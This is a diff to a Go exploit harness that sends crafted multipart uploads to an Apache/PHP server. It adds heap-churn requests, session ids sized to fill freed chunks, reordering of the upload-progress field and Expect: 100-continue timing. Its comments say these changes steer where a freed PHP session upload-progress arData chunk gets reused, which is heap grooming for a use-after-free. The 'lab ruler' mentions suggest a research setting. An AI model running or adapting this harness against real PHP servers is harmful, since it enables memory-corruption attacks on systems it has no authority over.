@@ -77,10 +77,24 @@ func rotateParts(size int) []part {
 	return parts
 }
 
+// churnParts is a heap-churn request: a fresh session id so the handler
+// allocates and frees its own serialized session blob, the progress field so
+// the upload-progress entry is created, and fields bytesN(size) wide.
+// Repeating it moves the prefork child's heap before the pair is fired.
+func churnParts(round, size, fields int) []part {
+    parts := []part{
+        {name: sessionName, data: []byte(fmt.Sprintf("churnid%06d", round))},
+        {name: progressName, data: pvBytes()},
+    }
+    for i := 0; i < fields; i++ {
+        parts = append(parts, part{name: fmt.Sprintf("h%04d", i%10000), data: bytesN(size, 'C')})
+    }
+    return parts
+}
+
 // sessionName is the POST field and cookie name PHP uses; the lab ruler
 // renames session.name, so -sname must match it there.
 var sessionName = "PHPSESSID"
-
 // progressName is the upload-progress POST field; the lab ruler renames
 // session.upload_progress.name, so -pname must match it there.
 var progressName = "PHP_SESSION_UPLOAD_PROGRESS"
@@ -105,6 +119,25 @@ var cookieSession string
 // plainProd sends a minimal producer: session id, progress name and the big
 // field only, with no filler fields.
 var plainProd bool
+
+// postedId replaces the producer's session id field when set. A long id frees
+// a big chunk onto the list the freed arData slot is later reused from.
+var postedId []byte
+
+func idBytes() []byte {
+	if len(postedId) > 0 {
+		return postedId
+	}
+	return []byte{0}
+}
+
+// expect100 adds an Expect: 100-continue header to every request.
+var expect100 bool
+
+// progPos is how many filler fields precede the session-id and
+// upload-progress pair in the producer, which moves the freed progress
+// entry to another point in the request's allocation sequence.
+var progPos = 1001
 
 func buildQuery(count, size int) string {
 	if count <= 0 {
@@ -161,19 +194,27 @@ func producerParts(hugeMB int) []part {
 		// A curl-shaped producer: no filler fields, so the freed arData
 		// chunk comes from the smallest possible request post.
 		return []part{
-			{name: sessionName, data: []byte{0}},
+			{name: sessionName, data: idBytes()},
 			{name: progressName, data: pvBytes()},
 			part{name: "big", data: bytesN(hugeMB*1024*1024, 'B')},
 		}
 	}
 	parts := make([]part, 0, 1005)
 	for i := 0; i < 1001; i++ {
+		if i == progPos {
+			parts = append(parts,
+				part{name: sessionName, data: idBytes()},
+				part{name: progressName, data: pvBytes()},
+			)
+		}
 		parts = append(parts, part{name: fmt.Sprintf("p%04d", i), data: []byte("x")})
 	}
-	parts = append(parts,
-		part{name: sessionName, data: []byte{0}},
-		part{name: progressName, data: pvBytes()},
-	)
+	if progPos >= 1001 {
+		parts = append(parts,
+			part{name: sessionName, data: idBytes()},
+			part{name: progressName, data: pvBytes()},
+		)
+	}
 	// Each file part costs PHP a multipart_buffer read buffer plus an
 	// rfc1867 temp file, so the count is an allocation axis of its own
 	// between the producer's free and the consumer's re-read.
@@ -298,6 +339,12 @@ func post(conn net.Conn, br *bufio.Reader, host, path string, body []byte, bound
 		"Content-Type: multipart/form-data; boundary=" + boundary + "\r\n" +
 		"Content-Length: " + strconv.Itoa(len(body)) + "\r\n" +
 		"Connection: " + keepalive + "\r\n"
+	if expect100 {
+		// Expect: 100-continue makes Apache wait for the body, which changes
+		// how the multipart body reaches PHP in reads and therefore where the
+		// arData free lands relative to later allocations.
+		hdr += "Expect: 100-continue\r\n"
+	}
 	if cookieExtra != "" || cookieSession != "" {
 		var cvals []string
 		if cookieSession != "" {
@@ -310,12 +357,26 @@ func post(conn net.Conn, br *bufio.Reader, host, path string, body []byte, bound
 	}
 	hdr += "\r\n"
 	errc := make(chan error, 1)
-	go func() {
-		_, werr := io.WriteString(conn, hdr)
-		if werr != nil {
-			errc <- werr
-			return
+	if _, werr := io.WriteString(conn, hdr); werr != nil {
+		return 0, nil, werr
+	}
+	if expect100 {
+		// Apache answers the headers with a 100 Continue interim reply before
+		// the body is read, so consume it and only then start the throttled
+		// body write. Without this the parser takes the interim reply for the
+		// final response and the row reports perr=EOF.
+		for {
+			interim, rerr := br.ReadString('\n')
+			if rerr != nil {
+				return 0, nil, rerr
+			}
+			if strings.TrimSpace(interim) == "" {
+				break
+			}
 		}
+	}
+	go func() {
+		var werr error
 		// Writing in throttled chunks makes the upload stall, which is what
 		// triggers php_session_rfc1867_update() more than once: each FILE_DATA
 		// event more than min_freq after the last one re-initialises the session
@@ -511,9 +572,20 @@ func main() {
 	clen := flag.Int("clen", 8, "extra Cookie header pair value length")
 	ck := flag.String("ck", "", "also present the session id in the Cookie header, with this value")
 	plainProdFlag := flag.Bool("plainprod", false, "send the producer without filler fields")
+	expectFlag := flag.Bool("expect", false, "send Expect: 100-continue on every request")
+	churn := flag.Int("churn", 0, "heap-churn requests on the pair connection before the pair")
+	churnSize := flag.Int("churnsize", 3000, "field length of a heap-churn request in bytes")
+	churnFields := flag.Int("churnfields", 8, "field count of a heap-churn request")
+	sidFlag := flag.String("sid", "", "session id the producer posts; its length sizes the freed chunk")
+	ppos := flag.Int("ppos", 1001, "filler fields posted before the session-id and upload-progress pair")
 	flag.Parse()
 	cookieSession = *ck
 	plainProd = *plainProdFlag
+	expect100 = *expectFlag
+	progPos = *ppos
+	if *sidFlag != "" {
+		postedId = []byte(*sidFlag)
+	}
 	queryExtra = buildQuery(*gn, *glen)
 	cookieExtra = buildCookies(*cn, *clen)
 	sessionName = *sname
@@ -578,6 +650,10 @@ func main() {
 			bw := "BNDRY12345"
 			_, _, _ = post(kconn, kbr, *host, *path, buildMultipart(warmupParts(), bw), bw, "keep-alive")
 			time.Sleep(500 * time.Millisecond)
+		}
+		// Churn the child's heap on the same connection the pair will use.
+		for r := 0; r < *churn; r++ {
+			_, _, _ = post(kconn, kbr, *host, *path, buildMultipart(churnParts(r, *churnSize, *churnFields), bp), bp, "keep-alive")
 		}
 	}
 	for p := 0; p < *pairs; p++ {
